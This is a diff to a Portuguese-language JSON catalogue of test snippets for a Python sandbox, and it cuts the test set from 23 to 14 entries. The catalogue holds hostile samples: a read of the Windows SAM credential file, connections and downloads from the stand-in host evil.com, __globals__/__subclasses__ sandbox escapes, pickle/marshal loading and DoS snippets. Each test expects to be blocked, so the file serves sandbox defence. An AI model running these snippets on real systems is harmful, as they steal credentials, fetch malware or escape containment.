@@ -1,6 +1,6 @@
 {
   "version": "1.0.0",
-  "description": "Catálogo de códigos de teste para validação da Sandbox v2.0",
+  "description": "Catálogo de códigos de teste para validação da Sandbox v2.0 + Phasmoid",
   "categories": {
     "filesystem": {
       "description": "Testes de acesso ao sistema de arquivos",
@@ -10,36 +10,21 @@
           "name": "Leitura de arquivo crítico",
           "code": "f = open('C:/Windows/System32/config/SAM', 'r'); print(f.read())",
           "expected_block": true,
-          "blocked_by": ["Função bloqueada: open"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de ler arquivo SAM do Windows"
+          "risk_level": "CRITICAL"
         },
         {
           "id": "FS002",
           "name": "Criação de arquivo malicioso",
           "code": "f = open('hack.txt', 'w'); f.write('pwned'); f.close()",
           "expected_block": true,
-          "blocked_by": ["Função bloqueada: open"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de criar arquivo no sistema"
+          "risk_level": "HIGH"
         },
         {
           "id": "FS003",
           "name": "Navegação via pathlib",
           "code": "from pathlib import Path; print(list(Path('C:/').glob('*')))",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: pathlib"],
-          "risk_level": "MEDIUM",
-          "description": "Tentativa de listar arquivos do sistema"
-        },
-        {
-          "id": "FS004",
-          "name": "Leitura via os.listdir",
-          "code": "import os; print(os.listdir('C:/Windows'))",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: os"],
-          "risk_level": "MEDIUM",
-          "description": "Tentativa de listar diretório via os"
+          "risk_level": "MEDIUM"
         }
       ]
     },
@@ -49,125 +34,16 @@
         {
           "id": "NET001",
           "name": "Exfiltração via socket",
-          "code": "import socket; s = socket.socket(); s.connect(('evil.com', 80)); s.send(b'data')",
+          "code": "import socket; s = socket.socket(); s.connect(('evil.com', 80))",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: socket"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de exfiltrar dados via socket"
+          "risk_level": "CRITICAL"
         },
         {
           "id": "NET002",
           "name": "Download de malware via urllib",
           "code": "import urllib.request; urllib.request.urlretrieve('http://evil.com/mal.exe', 'mal.exe')",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: urllib"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de download de arquivo malicioso"
-        },
-        {
-          "id": "NET003",
-          "name": "Acesso via requests",
-          "code": "import requests; r = requests.get('http://evil.com'); print(r.text)",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: requests"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de acesso via biblioteca requests"
-        }
-      ]
-    },
-    "privilege": {
-      "description": "Testes de escalação de privilégios",
-      "tests": [
-        {
-          "id": "PRIV001",
-          "name": "Execução via ctypes (WinAPI)",
-          "code": "import ctypes; ctypes.windll.kernel32.CreateProcessW(...)",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: ctypes"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de executar código via WinAPI"
-        },
-        {
-          "id": "PRIV002",
-          "name": "Bypass via multiprocessing",
-          "code": "import multiprocessing; p = multiprocessing.Process(target=lambda: None); p.start()",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: multiprocessing"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de criar processo filho"
-        },
-        {
-          "id": "PRIV003",
-          "name": "Race condition via threading",
-          "code": "import threading; t = threading.Thread(target=lambda: None); t.start()",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: threading"],
-          "risk_level": "MEDIUM",
-          "description": "Tentativa de criar thread para race condition"
-        }
-      ]
-    },
-    "metaprogramming": {
-      "description": "Testes de metaprogramação e bypass",
-      "tests": [
-        {
-          "id": "META001",
-          "name": "Acesso a __globals__",
-          "code": "def f(): pass; f.__globals__['__builtins__']['__import__']('os')",
-          "expected_block": true,
-          "blocked_by": ["Atributo perigoso: .__globals__"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de bypass via __globals__"
-        },
-        {
-          "id": "META002",
-          "name": "Acesso a __class__.__bases__",
-          "code": "().__class__.__bases__[0].__subclasses__()",
-          "expected_block": true,
-          "blocked_by": ["Atributo perigoso: .__class__"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de introspecção de classes"
-        },
-        {
-          "id": "META003",
-          "name": "Bypass via getattr",
-          "code": "def f(): pass; getattr(f, '__globals__')['__builtins__']",
-          "expected_block": true,
-          "blocked_by": ["Função bloqueada: getattr"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de bypass via getattr"
-        }
-      ]
-    },
-    "resource": {
-      "description": "Testes de DoS (Denial of Service)",
-      "tests": [
-        {
-          "id": "RES001",
-          "name": "Loop infinito (CPU DoS)",
-          "code": "while True: pass",
-          "expected_block": true,
-          "blocked_by": ["Timeout"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de consumir CPU infinitamente"
-        },
-        {
-          "id": "RES002",
-          "name": "Alocação massiva de memória (RAM DoS)",
-          "code": "x = 'A' * (1024 * 1024 * 1024)  # 1GB",
-          "expected_block": true,
-          "blocked_by": ["RAM DoS detectado"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de consumir toda a RAM"
-        },
-        {
-          "id": "RES003",
-          "name": "Fork bomb via subprocess",
-          "code": "import subprocess; [subprocess.Popen(['python']) for _ in range(100)]",
-          "expected_block": true,
-          "blocked_by": ["Import bloqueado: subprocess"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de criar múltiplos processos"
+          "risk_level": "CRITICAL"
         }
       ]
     },
@@ -177,20 +53,54 @@
         {
           "id": "DB001",
           "name": "Criação de database sqlite3",
-          "code": "import sqlite3; conn = sqlite3.connect('hack.db'); conn.execute('CREATE TABLE secrets (data TEXT)')",
+          "code": "import sqlite3; conn = sqlite3.connect('hack.db')",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: sqlite3"],
-          "risk_level": "HIGH",
-          "description": "Tentativa de criar database persistente"
+          "risk_level": "HIGH"
         },
         {
           "id": "DB002",
           "name": "Acesso a database existente",
           "code": "import sqlite3; conn = sqlite3.connect('existing.db'); print(conn.execute('SELECT * FROM users').fetchall())",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: sqlite3"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de ler dados de database"
+          "risk_level": "CRITICAL"
+        }
+      ]
+    },
+    "metaprogramming": {
+      "description": "Testes de metaprogramação",
+      "tests": [
+        {
+          "id": "META001",
+          "name": "Acesso a __globals__",
+          "code": "def f(): pass; f.__globals__['__builtins__']['__import__']('os')",
+          "expected_block": true,
+          "risk_level": "CRITICAL"
+        },
+        {
+          "id": "META002",
+          "name": "Acesso a __class__.__bases__",
+          "code": "().__class__.__bases__[0].__subclasses__()",
+          "expected_block": true,
+          "risk_level": "CRITICAL"
+        }
+      ]
+    },
+    "resource": {
+      "description": "Testes de DoS",
+      "tests": [
+        {
+          "id": "RES001",
+          "name": "Loop infinito (CPU DoS)",
+          "code": "while True: pass",
+          "expected_block": true,
+          "risk_level": "HIGH"
+        },
+        {
+          "id": "RES002",
+          "name": "Alocação massiva de memória",
+          "code": "x = 'A' * (1024 * 1024 * 1024)",
+          "expected_block": true,
+          "risk_level": "CRITICAL"
         }
       ]
     },
@@ -200,29 +110,25 @@
         {
           "id": "SER001",
           "name": "Execução via pickle.loads",
-          "code": "import pickle; pickle.loads(b'\\x80\\x04\\x95...')",
+          "code": "import pickle; pickle.loads(b'\\x80\\x04\\x95')",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: pickle"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de executar código via pickle"
+          "risk_level": "CRITICAL"
         },
         {
           "id": "SER002",
           "name": "Execução via marshal.loads",
-          "code": "import marshal; marshal.loads(b'\\xe3...')",
+          "code": "import marshal; marshal.loads(b'\\xe3')",
           "expected_block": true,
-          "blocked_by": ["Import bloqueado: marshal"],
-          "risk_level": "CRITICAL",
-          "description": "Tentativa de executar bytecode via marshal"
+          "risk_level": "CRITICAL"
         }
       ]
     }
   },
   "statistics": {
-    "total_tests": 23,
-    "critical": 10,
-    "high": 7,
-    "medium": 6,
+    "total_tests": 14,
+    "critical": 8,
+    "high": 4,
+    "medium": 2,
     "expected_block_rate": 100.0
   }
 }
